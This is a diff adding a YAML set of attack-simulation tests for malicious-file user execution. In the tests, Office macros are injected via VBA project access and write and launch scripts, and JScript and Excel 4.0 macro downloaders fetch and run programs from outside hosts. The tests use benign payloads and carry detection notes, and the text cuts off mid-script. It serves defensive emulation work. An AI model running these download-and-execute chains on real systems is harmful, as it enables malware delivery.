@@ -1,0 +1,1013 @@
+attack_technique: T1204.002
+display_name: 'User Execution: Malicious File'
+tactics:
+  - execution
+description: |
+  Adversaries rely on users opening files: Office documents with macros, script files, shortcuts and batch files delivered by phishing or ClickFix-style lures. These tests reproduce what happens after the user clicks: Office running macros that write and start scripts, script hosts and shortcuts downloading programs, and the traces ClickFix leaves in the Run dialog history.
+
+  Most tests need Microsoft Office. VBA project access is enabled only for the duration of a test and only if it was off before.
+defenses:
+  - Attack surface reduction rules that stop Office creating child processes, writing executables and running Win32
+    API calls from macros.
+  - Blocking macros in files from the internet (Mark of the Web) and disabling Excel 4.0 macros.
+  - User awareness of ClickFix lures, and alerting on script hosts and Office starting command interpreters.
+tests:
+  - id: 4a8dc4a8-9c53-430a-a3c4-0b6210f3b39b
+    name: Macro writes a .jse script and runs it with cscript (OSTap style)
+    description: Runs an Office macro that writes a JScript file to C:\Users\Public and starts it with cscript.exe,
+      the way the OSTap downloader is delivered.
+    source:
+      type: art
+      art_guid: 8bebc690-18c7-4549-bc98-210f7019efff
+      art_name: OSTap Style Macro Execution
+      changes: ART's Invoke-MalDoc.ps1 is inlined, so nothing is downloaded; VBA project access (AccessVBOM) is always
+        turned off again, even on errors, and the test is skipped if it is already on, so a user's setting is never
+        removed (Invoke-MalDoc deletes it either way); skipped if the script file already exists; success checks the
+        macro wrote the script; cleanup removes it and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      ms_product:
+        description: Office application to use, Word or Excel.
+        type: string
+        default: Word
+      jse_path:
+        description: Script file the macro writes.
+        type: string
+        default: C:\Users\Public\art.jse
+    dependencies:
+      - check: try { $app = New-Object -ComObject "#{ms_product}.Application"; $app.Quit(); exit 0 } catch { exit
+          1 }
+        shell: powershell
+        description: Microsoft Office (#{ms_product}) is installed
+      - check: |
+          $on = Get-ChildItem "HKCU:\Software\Microsoft\Office" -ErrorAction SilentlyContinue | Where-Object {
+              (Get-ItemProperty -Path "$($_.PSPath)\#{ms_product}\Security" -Name AccessVBOM -ErrorAction SilentlyContinue).AccessVBOM -eq 1 }
+          if ($on) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: Trust access to the VBA project object model (AccessVBOM) is not already enabled
+      - check: if (Test-Path "#{jse_path}") { exit 1 } else { exit 0 }
+        shell: powershell
+        description: The script file does not exist yet
+    execute:
+      shell: powershell
+      command: |
+        function Invoke-SimTestMacro([string]$Product, [string]$Code, [string]$Sub = "Test", [switch]$NoWrap) {
+          $app = New-Object -ComObject "$Product.Application"
+          $key = "HKCU:\Software\Microsoft\Office\$($app.Version)\$Product\Security"
+          if (-not (Test-Path $key)) { New-Item -Path $key -Force | Out-Null }
+          Set-ItemProperty -Path $key -Name AccessVBOM -Value 1
+          try {
+            if (-not $NoWrap) { $Code = "Sub $Sub()`n$Code`nEnd Sub" }
+            if ($Product -eq "Word") { $doc = $app.Documents.Add() } else { $doc = $app.Workbooks.Add() }
+            $comp = $doc.VBProject.VBComponents.Add(1)
+            $comp.CodeModule.AddFromString($Code)
+            $app.Run($Sub)
+            $doc.Close(0)
+          } finally {
+            $app.Quit()
+            Remove-ItemProperty -Path $key -Name AccessVBOM -ErrorAction SilentlyContinue
+            [void][Runtime.InteropServices.Marshal]::ReleaseComObject($app)
+          }
+        }
+        $code = "   Open `"#{jse_path}`" For Output As #1`n   Write #1, `"WScript.Quit`"`n   Close #1`n   Shell$ `"cscript.exe #{jse_path}`"`n"
+        Invoke-SimTestMacro -Product "#{ms_product}" -Code $code
+        Start-Sleep -Seconds 2
+        if (-not (Test-Path "#{jse_path}")) { Write-Error "the macro did not write the script"; exit 1 }
+        exit 0
+    success_criteria: The macro writes the .jse file and starts cscript.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "#{jse_path}" -Force -ErrorAction SilentlyContinue
+      verify: |-
+        $on = Get-ChildItem "HKCU:\Software\Microsoft\Office" -ErrorAction SilentlyContinue | Where-Object {
+            (Get-ItemProperty -Path "$($_.PSPath)\#{ms_product}\Security" -Name AccessVBOM -ErrorAction SilentlyContinue).AccessVBOM -eq 1 }
+        if ($on) { exit 1 }
+        if (Test-Path "#{jse_path}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Office applications (WINWORD.EXE, EXCEL.EXE) starting cmd, powershell, wscript, cscript, mshta or explorer
+        (Sysmon 1, Security 4688); Office writing scripts or executables (Sysmon 11); script hosts and LNK files downloading
+        and starting programs; ASR rule events (Microsoft-Windows-Windows Defender/Operational 1121/1122).
+      false_positives: Legitimate macros in business workbooks start helper programs occasionally; build an allow
+        list of known documents and paths.
+    references:
+      - https://attack.mitre.org/techniques/T1204/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.002/T1204.002.yaml
+
+  - id: 9ab02f9b-48b7-4132-87f4-152f8eb49ce5
+    name: Payload downloaded by a JScript file run with cscript (OSTap style)
+    description: Writes a JScript downloader and runs it with cscript //E:JScript; it fetches a file over HTTPS with
+      MSXML2.ServerXMLHTTP and saves it with ADODB.Stream, as OSTap does.
+    source:
+      type: art
+      art_guid: 3f3af983-118a-4fa1-85d3-ba4daa739d80
+      art_name: OSTap Payload Download
+      changes: The download is ART's LICENSE.txt pinned to ART commit a0e3f9b (ART uses the master branch); the script
+        and the download live in the test's own folder (ART saves ostapout.txt to whatever the current folder is);
+        success checks the file was saved; cleanup removes the folder and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      file_url:
+        description: File to download.
+        type: string
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/LICENSE.txt
+    execute:
+      shell: cmd
+      command: |
+        set "D=%TEMP%\simtest-T1204-ostap"
+        rmdir /s /q "%D%" >nul 2>&1
+        mkdir "%D%" || exit /b 1
+        cd /d "%D%"
+        echo var url = "#{file_url}", fso = WScript.CreateObject('Scripting.FileSystemObject'), request, stream; request = WScript.CreateObject('MSXML2.ServerXMLHTTP'); request.open('GET', url, false); request.send(); if (request.status === 200) {stream = WScript.CreateObject('ADODB.Stream'); stream.Open(); stream.Type = 1; stream.Write(request.responseBody); stream.Position = 0; stream.SaveToFile('ostapout.txt', 1); stream.Close();} else {WScript.Quit(1);}WScript.Quit(0); > "%D%\OSTapGet.js"
+        cscript //nologo //E:Jscript "%D%\OSTapGet.js" || exit /b 1
+        if not exist "%D%\ostapout.txt" exit /b 1
+        exit /b 0
+    success_criteria: cscript saves the downloaded file as ostapout.txt.
+    cleanup:
+      shell: cmd
+      command: |
+        cd /d "%TEMP%"
+        rmdir /s /q "%TEMP%\simtest-T1204-ostap" >nul 2>&1
+      verify: |
+        if exist "%TEMP%\simtest-T1204-ostap" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: Office applications (WINWORD.EXE, EXCEL.EXE) starting cmd, powershell, wscript, cscript, mshta or explorer
+        (Sysmon 1, Security 4688); Office writing scripts or executables (Sysmon 11); script hosts and LNK files downloading
+        and starting programs; ASR rule events (Microsoft-Windows-Windows Defender/Operational 1121/1122). cscript.exe
+        making HTTPS requests (Sysmon 3) and writing files.
+      false_positives: Rare for script hosts to download files on user endpoints.
+    references:
+      - https://attack.mitre.org/techniques/T1204/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.002/T1204.002.yaml
+
+  - id: 4aae173c-afce-492a-974f-1f586547b0c7
+    name: Macro runs cmd /c choice as a delay (maldoc)
+    description: Runs an Office macro that starts cmd.exe /c choice /C Y /N /D Y /T 3, a delay trick maldocs use before
+      their next stage.
+    source:
+      type: art
+      art_guid: 0330a5d2-a45a-4272-a9ee-e364411c4b18
+      art_name: Maldoc choice flags command execution
+      changes: ART's Invoke-MalDoc.ps1 is inlined, so nothing is downloaded; VBA project access (AccessVBOM) is always
+        turned off again, even on errors, and the test is skipped if it is already on, so a user's setting is never
+        removed (Invoke-MalDoc deletes it either way); success checks choice.exe was started with those flags while
+        the macro ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      ms_product:
+        description: Office application to use, Word or Excel.
+        type: string
+        default: Word
+    dependencies:
+      - check: try { $app = New-Object -ComObject "#{ms_product}.Application"; $app.Quit(); exit 0 } catch { exit
+          1 }
+        shell: powershell
+        description: Microsoft Office (#{ms_product}) is installed
+      - check: |
+          $on = Get-ChildItem "HKCU:\Software\Microsoft\Office" -ErrorAction SilentlyContinue | Where-Object {
+              (Get-ItemProperty -Path "$($_.PSPath)\#{ms_product}\Security" -Name AccessVBOM -ErrorAction SilentlyContinue).AccessVBOM -eq 1 }
+          if ($on) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: Trust access to the VBA project object model (AccessVBOM) is not already enabled
+    execute:
+      shell: powershell
+      command: |
+        function Invoke-SimTestMacro([string]$Product, [string]$Code, [string]$Sub = "Test", [switch]$NoWrap) {
+          $app = New-Object -ComObject "$Product.Application"
+          $key = "HKCU:\Software\Microsoft\Office\$($app.Version)\$Product\Security"
+          if (-not (Test-Path $key)) { New-Item -Path $key -Force | Out-Null }
+          Set-ItemProperty -Path $key -Name AccessVBOM -Value 1
+          try {
+            if (-not $NoWrap) { $Code = "Sub $Sub()`n$Code`nEnd Sub" }
+            if ($Product -eq "Word") { $doc = $app.Documents.Add() } else { $doc = $app.Workbooks.Add() }
+            $comp = $doc.VBProject.VBComponents.Add(1)
+            $comp.CodeModule.AddFromString($Code)
+            $app.Run($Sub)
+            $doc.Close(0)
+          } finally {
+            $app.Quit()
+            Remove-ItemProperty -Path $key -Name AccessVBOM -ErrorAction SilentlyContinue
+            [void][Runtime.InteropServices.Marshal]::ReleaseComObject($app)
+          }
+        }
+        $code = "  a = Shell(`"cmd.exe /c choice /C Y /N /D Y /T 3`", vbNormalFocus)"
+        Invoke-SimTestMacro -Product "#{ms_product}" -Code $code
+        $seen = Get-CimInstance Win32_Process -Filter "Name='choice.exe'" | Where-Object { $_.CommandLine -match "/T 3" }
+        if (-not $seen) { Write-Error "choice.exe was not started"; exit 1 }
+        exit 0
+    success_criteria: choice.exe runs with /C Y /N /D Y /T 3 as a child of the macro's cmd.exe.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 4
+      verify: |
+        $on = Get-ChildItem "HKCU:\Software\Microsoft\Office" -ErrorAction SilentlyContinue | Where-Object {
+            (Get-ItemProperty -Path "$($_.PSPath)\#{ms_product}\Security" -Name AccessVBOM -ErrorAction SilentlyContinue).AccessVBOM -eq 1 }
+        if ($on) { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: Office applications (WINWORD.EXE, EXCEL.EXE) starting cmd, powershell, wscript, cscript, mshta or explorer
+        (Sysmon 1, Security 4688); Office writing scripts or executables (Sysmon 11); script hosts and LNK files downloading
+        and starting programs; ASR rule events (Microsoft-Windows-Windows Defender/Operational 1121/1122). choice.exe
+        with /T used as a sleep.
+      false_positives: Legitimate macros in business workbooks start helper programs occasionally; build an allow
+        list of known documents and paths.
+    references:
+      - https://attack.mitre.org/techniques/T1204/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.002/T1204.002.yaml
+
+  - id: 17b42bc0-6e1f-4ea9-b85b-79c5690acafb
+    name: Macro writes a .jse script and runs it with wscript (OSTap JS)
+    description: Runs an Office macro that writes a JScript file and starts it through cmd.exe with wscript.exe //E:jscript.
+    source:
+      type: art
+      art_guid: add560ef-20d6-4011-a937-2c340f930911
+      art_name: OSTAP JS version
+      changes: ART's Invoke-MalDoc.ps1 is inlined, so nothing is downloaded; VBA project access (AccessVBOM) is always
+        turned off again, even on errors, and the test is skipped if it is already on, so a user's setting is never
+        removed (Invoke-MalDoc deletes it either way); skipped if the script file already exists; success checks the
+        macro wrote the script; cleanup removes it and is verified (ART leaves it).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      ms_product:
+        description: Office application to use, Word or Excel.
+        type: string
+        default: Word
+      jse_path:
+        description: Script file the macro writes.
+        type: string
+        default: C:\Users\Public\art.jse
+    dependencies:
+      - check: try { $app = New-Object -ComObject "#{ms_product}.Application"; $app.Quit(); exit 0 } catch { exit
+          1 }
+        shell: powershell
+        description: Microsoft Office (#{ms_product}) is installed
+      - check: |
+          $on = Get-ChildItem "HKCU:\Software\Microsoft\Office" -ErrorAction SilentlyContinue | Where-Object {
+              (Get-ItemProperty -Path "$($_.PSPath)\#{ms_product}\Security" -Name AccessVBOM -ErrorAction SilentlyContinue).AccessVBOM -eq 1 }
+          if ($on) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: Trust access to the VBA project object model (AccessVBOM) is not already enabled
+      - check: if (Test-Path "#{jse_path}") { exit 1 } else { exit 0 }
+        shell: powershell
+        description: The script file does not exist yet
+    execute:
+      shell: powershell
+      command: |
+        function Invoke-SimTestMacro([string]$Product, [string]$Code, [string]$Sub = "Test", [switch]$NoWrap) {
+          $app = New-Object -ComObject "$Product.Application"
+          $key = "HKCU:\Software\Microsoft\Office\$($app.Version)\$Product\Security"
+          if (-not (Test-Path $key)) { New-Item -Path $key -Force | Out-Null }
+          Set-ItemProperty -Path $key -Name AccessVBOM -Value 1
+          try {
+            if (-not $NoWrap) { $Code = "Sub $Sub()`n$Code`nEnd Sub" }
+            if ($Product -eq "Word") { $doc = $app.Documents.Add() } else { $doc = $app.Workbooks.Add() }
+            $comp = $doc.VBProject.VBComponents.Add(1)
+            $comp.CodeModule.AddFromString($Code)
+            $app.Run($Sub)
+            $doc.Close(0)
+          } finally {
+            $app.Quit()
+            Remove-ItemProperty -Path $key -Name AccessVBOM -ErrorAction SilentlyContinue
+            [void][Runtime.InteropServices.Marshal]::ReleaseComObject($app)
+          }
+        }
+        $code = "   Open `"#{jse_path}`" For Output As #1`n   Write #1, `"WScript.Quit`"`n   Close #1`n   a = Shell(`"cmd.exe /c wscript.exe //E:jscript #{jse_path}`", vbNormalFocus)`n"
+        Invoke-SimTestMacro -Product "#{ms_product}" -Code $code
+        Start-Sleep -Seconds 2
+        if (-not (Test-Path "#{jse_path}")) { Write-Error "the macro did not write the script"; exit 1 }
+        exit 0
+    success_criteria: The macro writes the .jse file and starts wscript through cmd.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "#{jse_path}" -Force -ErrorAction SilentlyContinue
+      verify: |-
+        $on = Get-ChildItem "HKCU:\Software\Microsoft\Office" -ErrorAction SilentlyContinue | Where-Object {
+            (Get-ItemProperty -Path "$($_.PSPath)\#{ms_product}\Security" -Name AccessVBOM -ErrorAction SilentlyContinue).AccessVBOM -eq 1 }
+        if ($on) { exit 1 }
+        if (Test-Path "#{jse_path}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Office applications (WINWORD.EXE, EXCEL.EXE) starting cmd, powershell, wscript, cscript, mshta or explorer
+        (Sysmon 1, Security 4688); Office writing scripts or executables (Sysmon 11); script hosts and LNK files downloading
+        and starting programs; ASR rule events (Microsoft-Windows-Windows Defender/Operational 1121/1122).
+      false_positives: Legitimate macros in business workbooks start helper programs occasionally; build an allow
+        list of known documents and paths.
+    references:
+      - https://attack.mitre.org/techniques/T1204/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.002/T1204.002.yaml
+
+  - id: dbf4a338-bff3-4e8d-82f6-579e7527ea2f
+    name: Macro writes a batch file to TEMP and runs it
+    description: Runs an Office macro that writes a batch file (which starts Calculator) to the user's TEMP folder
+      and runs it with cmd.exe.
+    source:
+      type: art
+      art_guid: 9215ea92-1ded-41b7-9cd6-79f9a78397aa
+      art_name: Office launching .bat file from AppData
+      changes: ART's Invoke-MalDoc.ps1 is inlined, so nothing is downloaded; VBA project access (AccessVBOM) is always
+        turned off again, even on errors, and the test is skipped if it is already on, so a user's setting is never
+        removed (Invoke-MalDoc deletes it either way); Calculator processes running before are recorded and only new
+        ones are stopped (ART stops every process whose path contains 'calculator'); success checks the macro wrote
+        the batch file; cleanup removes it and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      ms_product:
+        description: Office application to use, Word or Excel.
+        type: string
+        default: Word
+    dependencies:
+      - check: try { $app = New-Object -ComObject "#{ms_product}.Application"; $app.Quit(); exit 0 } catch { exit
+          1 }
+        shell: powershell
+        description: Microsoft Office (#{ms_product}) is installed
+      - check: |
+          $on = Get-ChildItem "HKCU:\Software\Microsoft\Office" -ErrorAction SilentlyContinue | Where-Object {
+              (Get-ItemProperty -Path "$($_.PSPath)\#{ms_product}\Security" -Name AccessVBOM -ErrorAction SilentlyContinue).AccessVBOM -eq 1 }
+          if ($on) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: Trust access to the VBA project object model (AccessVBOM) is not already enabled
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1204-calc-before.txt"
+        function Invoke-SimTestMacro([string]$Product, [string]$Code, [string]$Sub = "Test", [switch]$NoWrap) {
+          $app = New-Object -ComObject "$Product.Application"
+          $key = "HKCU:\Software\Microsoft\Office\$($app.Version)\$Product\Security"
+          if (-not (Test-Path $key)) { New-Item -Path $key -Force | Out-Null }
+          Set-ItemProperty -Path $key -Name AccessVBOM -Value 1
+          try {
+            if (-not $NoWrap) { $Code = "Sub $Sub()`n$Code`nEnd Sub" }
+            if ($Product -eq "Word") { $doc = $app.Documents.Add() } else { $doc = $app.Workbooks.Add() }
+            $comp = $doc.VBProject.VBComponents.Add(1)
+            $comp.CodeModule.AddFromString($Code)
+            $app.Run($Sub)
+            $doc.Close(0)
+          } finally {
+            $app.Quit()
+            Remove-ItemProperty -Path $key -Name AccessVBOM -ErrorAction SilentlyContinue
+            [void][Runtime.InteropServices.Marshal]::ReleaseComObject($app)
+          }
+        }
+        $bat = "$env:TEMP\simtest-art1204.bat"
+        $code = "   Open `"$bat`" For Output As #1`n   Write #1, `"calc.exe`"`n   Close #1`n   a = Shell(`"cmd.exe /c $bat `", vbNormalFocus)`n"
+        Invoke-SimTestMacro -Product "#{ms_product}" -Code $code
+        Start-Sleep -Seconds 2
+        if (-not (Test-Path $bat)) { Write-Error "the macro did not write the batch file"; exit 1 }
+        exit 0
+    success_criteria: The macro writes the batch file and runs it.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1204-calc-before.txt" -ErrorAction SilentlyContinue)
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id } | Stop-Process -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:TEMP\simtest-art1204.bat", "$env:TEMP\simtest-T1204-calc-before.txt" -Force -ErrorAction SilentlyContinue
+      verify: |-
+        $on = Get-ChildItem "HKCU:\Software\Microsoft\Office" -ErrorAction SilentlyContinue | Where-Object {
+            (Get-ItemProperty -Path "$($_.PSPath)\#{ms_product}\Security" -Name AccessVBOM -ErrorAction SilentlyContinue).AccessVBOM -eq 1 }
+        if ($on) { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-art1204.bat") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Office applications (WINWORD.EXE, EXCEL.EXE) starting cmd, powershell, wscript, cscript, mshta or explorer
+        (Sysmon 1, Security 4688); Office writing scripts or executables (Sysmon 11); script hosts and LNK files downloading
+        and starting programs; ASR rule events (Microsoft-Windows-Windows Defender/Operational 1121/1122). cmd.exe
+        running a .bat from TEMP as a child of an Office application.
+      false_positives: Legitimate macros in business workbooks start helper programs occasionally; build an allow
+        list of known documents and paths.
+    references:
+      - https://attack.mitre.org/techniques/T1204/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.002/T1204.002.yaml
+
+  - id: 0ae0e68a-6888-41b5-a8b1-e93db0d00887
+    name: Excel 4.0 (XLM) macro downloads and runs a program
+    description: Builds an Excel 4.0 macro sheet whose formulas write a VBScript downloader, run it through explorer.exe
+      to fetch Process Explorer from live.sysinternals.com, then start it.
+    source:
+      type: art
+      art_guid: 4ea1fc97-8a46-4b4e-ba48-af43d2a98052
+      art_name: Excel 4 Macro
+      changes: ART's macro sheet is used as is; skipped if the VBScript or procexp.exe already exist in TEMP, so cleanup
+        never removes a user's copy; Process Explorer instances running before are recorded and only new ones are
+        stopped; success checks the downloaded program arrived; cleanup removes both files and is verified. Excel
+        blocks XLM macros by default in current Microsoft 365 builds, which shows up here as a failure to download.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      download_url:
+        description: Program the macro downloads.
+        type: string
+        default: https://live.sysinternals.com/procexp.exe
+      uname:
+        description: User folder name used in paths.
+        type: string
+        default: $env:Username
+    dependencies:
+      - check: try { $app = New-Object -ComObject "Excel.Application"; $app.Quit(); exit 0 } catch { exit 1 }
+        shell: powershell
+        description: Microsoft Office (Excel) is installed
+      - check: if ((Test-Path "$env:TEMP\atomic_redteam_x4m_exec.vbs") -or (Test-Path "$env:TEMP\procexp.exe")) {
+          exit 1 } else { exit 0 }
+        shell: powershell
+        description: atomic_redteam_x4m_exec.vbs and procexp.exe do not already exist in TEMP
+    execute:
+      shell: powershell
+      command: |
+        $before = @(Get-Process -Name procexp* -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id)
+        $before | Set-Content "$env:TEMP\simtest-T1204-procexp-before.txt"
+        $xlApp = New-Object -COMObject "Excel.Application"
+        $xlApp.Visible = $True
+        $xlApp.DisplayAlerts = $False
+        $xlBook = $xlApp.Workbooks.Add()
+        $sheet = $xlBook.Excel4MacroSheets.Add()
+        if ("#{uname}" -ne "") { $sheet.Cells.Item(1,1) = "#{uname}" } else { $sheet.Cells.Item(1,1) = "=GET.WORKSPACE(26)" }
+        $sheet.Cells.Item(2,1) = "procexp.exe"
+        $sheet.Cells.Item(3,1) = "atomic_redteam_x4m_exec.vbs"
+        $sheet.Cells.Item(4,1) = "=IF(ISNUMBER(SEARCH(`"64`",GET.WORKSPACE(1))), GOTO(A5),)"
+        $sheet.Cells.Item(5,1) = "=FOPEN(`"C:\Users\`"&A1&`"\AppData\Local\Temp\`"&A3&`"`", 3)"
+        $sheet.Cells.Item(6,1) = "=FWRITELN(A5, `"url = `"`"#{download_url}`"`"`")"
+        $sheet.Cells.Item(7,1) = "=FWRITELN(A5, `"`")"
+        $sheet.Cells.Item(8,1) = "=FWRITELN(A5, `"Set winHttp = CreateObject(`"`"WinHTTP.WinHTTPrequest.5.1`"`")`")"
+        $sheet.Cells.Item(9,1) = "=FWRITELN(A5, `"winHttp.Open `"`"GET`"`", url, False`")"
+        $sheet.Cells.Item(10,1) = "=FWRITELN(A5, `"winHttp.Send`")"
+        $sheet.Cells.Item(11,1) = "=FWRITELN(A5, `"If winHttp.Status = 200 Then`")"
+        $sheet.Cells.Item(12,1) = "=FWRITELN(A5, `"Set oStream = CreateObject(`"`"ADODB.Stream`"`")`")"
+        $sheet.Cells.Item(13,1) = "=FWRITELN(A5, `"oStream.Open`")"
+        $sheet.Cells.Item(14,1) = "=FWRITELN(A5, `"oStream.Type = 1`")"
+        $sheet.Cells.Item(15,1) = "=FWRITELN(A5, `"oStream.Write winHttp.responseBody`")"
+        $sheet.Cells.Item(16,1) = "=FWRITELN(A5, `"oStream.SaveToFile `"`"C:\Users\`"&A1&`"\AppData\Local\Temp\`"&A2&`"`"`", 2`")"
+        $sheet.Cells.Item(17,1) = "=FWRITELN(A5, `"oStream.Close`")"
+        $sheet.Cells.Item(18,1) = "=FWRITELN(A5, `"End If`")"
+        $sheet.Cells.Item(19,1) = "=FCLOSE(A5)"
+        $sheet.Cells.Item(20,1) = "=EXEC(`"explorer.exe C:\Users\`"&A1&`"\AppData\Local\Temp\`"&A3&`"`")"
+        $sheet.Cells.Item(21,1) = "=WAIT(NOW()+`"00:00:05`")"
+        $sheet.Cells.Item(22,1) = "=EXEC(`"explorer.exe C:\Users\`"&A1&`"\AppData\Local\Temp\`"&A2&`"`")"
+        $sheet.Cells.Item(23,1) = "=HALT()"
+        $sheet.Cells.Item(1,1).Name = "runme"
+        $xlApp.Run("runme")
+        $xlApp.Quit()
+        [void][System.Runtime.Interopservices.Marshal]::ReleaseComObject($xlBook)
+        [void][System.Runtime.Interopservices.Marshal]::ReleaseComObject($xlApp)
+        Start-Sleep -Seconds 5
+        if (-not (Test-Path "$env:TEMP\procexp.exe")) { Write-Error "the macro did not download the program"; exit 1 }
+        exit 0
+    success_criteria: The XLM macro writes the VBScript, which downloads procexp.exe to TEMP.
+    cleanup:
+      shell: powershell
+      command: |
+        $before = @(Get-Content "$env:TEMP\simtest-T1204-procexp-before.txt" -ErrorAction SilentlyContinue)
+        Get-Process -Name procexp* -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id } | Stop-Process -Force -ErrorAction SilentlyContinue
+        Start-Sleep -Seconds 1
+        Remove-Item "$env:TEMP\atomic_redteam_x4m_exec.vbs", "$env:TEMP\procexp.exe", "$env:TEMP\simtest-T1204-procexp-before.txt" -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\atomic_redteam_x4m_exec.vbs") -or (Test-Path "$env:TEMP\procexp.exe")) { exit
+        1 } else { exit 0 }
+    analyst_notes:
+      triage: Office applications (WINWORD.EXE, EXCEL.EXE) starting cmd, powershell, wscript, cscript, mshta or explorer
+        (Sysmon 1, Security 4688); Office writing scripts or executables (Sysmon 11); script hosts and LNK files downloading
+        and starting programs; ASR rule events (Microsoft-Windows-Windows Defender/Operational 1121/1122). EXCEL.EXE
+        with Excel4MacroSheets; explorer.exe starting a .vbs from TEMP; wscript downloading an executable.
+      false_positives: Legitimate macros in business workbooks start helper programs occasionally; build an allow
+        list of known documents and paths.
+    references:
+      - https://attack.mitre.org/techniques/T1204/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.002/T1204.002.yaml
+
+  - id: 27f934f1-5832-4c9b-a50d-31ae68725e54
+    name: Macro fetches JScript with headless Chrome and runs it (maldoc)
+    description: Runs ART's Word macro, which starts Chrome headless to fetch a JScript payload from GitHub and evaluates
+      it through ScriptControl in an x86 mshta host; the payload starts Calculator.
+    source:
+      type: art
+      art_guid: a19ee671-ed98-4e9d-b19c-d1954a51585a
+      art_name: Headless Chrome code execution via VBA
+      changes: ART's Invoke-MalDoc.ps1 is inlined, so nothing is downloaded; VBA project access (AccessVBOM) is always
+        turned off again, even on errors, and the test is skipped if it is already on, so a user's setting is never
+        removed (Invoke-MalDoc deletes it either way); the macro comes from the hash-pinned manifest and its payload
+        URL is pinned to ART commit a0e3f9b (ART fetches from master); mshta and Calculator processes running before
+        are recorded and only new ones are stopped (ART stops every mshta); success checks Chrome was started headless
+        by the macro.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      ms_product:
+        description: Office application (the macro is written for Word).
+        type: string
+        default: Word
+    dependencies:
+      - tool: art-t1204-chromeexec-macro
+      - check: try { $app = New-Object -ComObject "Word.Application"; $app.Quit(); exit 0 } catch { exit 1 }
+        shell: powershell
+        description: Microsoft Office (Word) is installed
+      - check: |
+          $on = Get-ChildItem "HKCU:\Software\Microsoft\Office" -ErrorAction SilentlyContinue | Where-Object {
+              (Get-ItemProperty -Path "$($_.PSPath)\#{ms_product}\Security" -Name AccessVBOM -ErrorAction SilentlyContinue).AccessVBOM -eq 1 }
+          if ($on) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: Trust access to the VBA project object model (AccessVBOM) is not already enabled
+      - check: if (Get-Item (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\App Paths\chrome.exe'
+          -ErrorAction SilentlyContinue).'(Default)' -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Google Chrome is installed
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name mshta -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1204-mshta-before.txt"
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1204-calc-before.txt"
+        function Invoke-SimTestMacro([string]$Product, [string]$Code, [string]$Sub = "Test", [switch]$NoWrap) {
+          $app = New-Object -ComObject "$Product.Application"
+          $key = "HKCU:\Software\Microsoft\Office\$($app.Version)\$Product\Security"
+          if (-not (Test-Path $key)) { New-Item -Path $key -Force | Out-Null }
+          Set-ItemProperty -Path $key -Name AccessVBOM -Value 1
+          try {
+            if (-not $NoWrap) { $Code = "Sub $Sub()`n$Code`nEnd Sub" }
+            if ($Product -eq "Word") { $doc = $app.Documents.Add() } else { $doc = $app.Workbooks.Add() }
+            $comp = $doc.VBProject.VBComponents.Add(1)
